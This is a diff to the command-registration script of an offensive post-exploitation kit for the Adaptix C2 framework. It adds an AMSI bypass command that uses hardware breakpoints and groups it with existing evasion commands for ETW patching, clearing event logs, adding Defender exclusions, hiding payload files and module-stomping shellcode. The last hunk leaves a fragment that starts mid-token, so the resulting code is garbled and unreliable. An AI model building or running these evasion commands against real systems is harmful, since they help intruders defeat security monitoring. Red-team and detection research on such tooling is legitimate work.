@@ -324,6 +324,13 @@ cmd_amsipatch.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
     ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "amsipatch")}"`, "BOF: amsipatch");
 });
 
+var cmd_amsi_hwbp = ax.create_command("bof-amsi-hwbp", "AMSI bypass via per-thread hardware breakpoint + VEH (arm|off)", "bof-amsi-hwbp");
+cmd_amsi_hwbp.addArgString("action", "arm (default) or off", "arm");
+cmd_amsi_hwbp.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
+    let params = ax.bof_pack("cstr", [parsed_json["action"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "amsi-hwbp")}" ${params}`, "BOF: amsi-hwbp");
+});
+
 var cmd_hidefile = ax.create_command("bof-hidefile", "Mark a file or directory hidden + system", "bof-hidefile C:\\Temp\\payload.exe");
 cmd_hidefile.addArgString("path", true, "File or directory path");
 cmd_hidefile.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
@@ -2317,6 +2324,7 @@ ax.register_commands_group(group_creds, ["beacon"], ["windows"], []);
 
 var group_privesc = ax.create_commands_group("AdaptixBOFKit-Privesc-Evasion", [
     cmd_tokenpriv, cmd_uacstatus, cmd_unhook, cmd_etwpatch, cmd_amsipatch,
+    cmd_amsi_hwbp,
     cmd_hidefile, cmd_cleareventlog, cmd_addexclusion,
     cmd_enableefs, cmd_blindeventlog, cmd_enumexclusions, cmd_delexclusion,
     cmd_dllhijack,
@@ -2353,12 +2361,7 @@ var group_post = ax.create_commands_group("AdaptixBOFKit-Post", [
     cmd_filedel_secure, cmd_certstore_drop, cmd_rpcss_token
 ]);
 ax.register_commands_group(group_post, ["beacon"], ["windows"], []);
-un shellcode from inside a loaded module", "bof-module-stomping amsi.dll C:\\temp\\payload.bin 1000");
-cmd_module_stomping.addArgString("module", true, "Module name or path");
-cmd_module_stomping.addArgString("file", true, "Raw x64 shellcode file");
-cmd_module_stomping.addArgString("offset", "Hex offset/RVA into the module", "1000");
-cmd_module_stomping.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr,cstr", [parsed_json["module"], parsed_json["file"], parsed_json["offset"]]);
+son["file"], parsed_json["offset"]]);
     ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "module-stomping")}" ${params}`, "BOF: module-stomping");
 });
 
